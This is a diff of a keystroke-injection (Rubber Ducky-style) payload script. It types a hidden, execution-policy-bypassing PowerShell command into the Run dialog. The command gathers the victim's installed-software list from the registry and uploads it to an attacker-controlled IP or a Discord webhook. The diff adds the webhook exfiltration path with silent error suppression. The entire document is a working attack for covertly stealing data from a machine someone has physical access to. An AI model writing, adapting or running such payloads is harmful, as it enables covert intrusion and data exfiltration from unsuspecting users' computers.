@@ -3,8 +3,18 @@ DELAY 1800
 GUI r
 DELAY 700
 STRING powershell -w hidden -nop -ep bypass -c
-STRING  "$o=$env:TEMP+'\ap.txt';$k='HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*';Get-I
-STRING temProperty
-STRING  $k|%{$_.DisplayName+' '+$_.DisplayVersion}|Out-File $o -Encoding utf8;$w=New-Object
-STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$o)|Out-Null"
+STRING  "$sg=@{s='#SINK#';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};function UD($f){if(!(Test-Path
+STRING  $f)){return};if($sg.s -eq
+STRING  'discord'){$b='----bd'+[guid]::NewGuid().ToString('N');$e=[Text.Encoding]::GetEncoding('iso-88
+STRING 59-1');$n=[IO.Path]::GetFileName($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposi
+STRING tion:
+STRING  form-data; name=`"files[0]`"; filename=`"$n`"`r`nContent-Type:
+STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
+STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
+STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
+STRING h{}}else{try{(New-Object
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\ap.txt';reg query
+STRING  HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall /s /v DisplayName
+STRING  2>$null|Select-String 'DisplayName'|%{($_.Line -split 'REG_SZ')[1]}|Out-File $o -Encoding
+STRING  utf8;UD $o"
 ENTER
